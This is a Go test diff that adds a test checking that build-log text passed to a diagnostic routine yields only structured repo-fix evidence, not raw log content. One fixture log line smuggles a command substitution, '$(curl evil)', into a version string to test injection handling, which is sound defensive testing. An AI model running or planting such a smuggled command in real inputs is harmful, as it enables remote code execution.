@@ -11,6 +11,7 @@ import (
 	"testing"
 	"time"
 
+	"github.com/glincker/levelrail/internal/diagnose"
 	"github.com/glincker/levelrail/internal/gitwriteback"
 	"github.com/glincker/levelrail/internal/repofix"
 	"github.com/glincker/levelrail/internal/store"
@@ -237,5 +238,17 @@ func TestRepoFixSharedCredentialNeedsWriteSensitive(t *testing.T) {
 	}
 	if cred, err := credential("plain-low", true); err != nil || cred.via != "app_token" {
 		t.Fatalf("own token: %q %v", cred.via, err)
+	}
+}
+
+func TestRepoFixEvidenceCarriesNoLogText(t *testing.T) {
+	t.Parallel()
+	in := diagnose.Input{RecentLogLines: []string{
+		`The engine "node" is incompatible with this module. Expected version ">=22 $(curl evil)". Got "18.0.0"`,
+		"Railpack could not determine how to build the app.",
+	}}
+	ev := repoFixEvidence(in, diagnose.Analyze(in))
+	if ev != (repofix.Evidence{NodeMajor: 22, NoBuildPlan: true}) {
+		t.Fatalf("evidence: %+v", ev)
 	}
 }
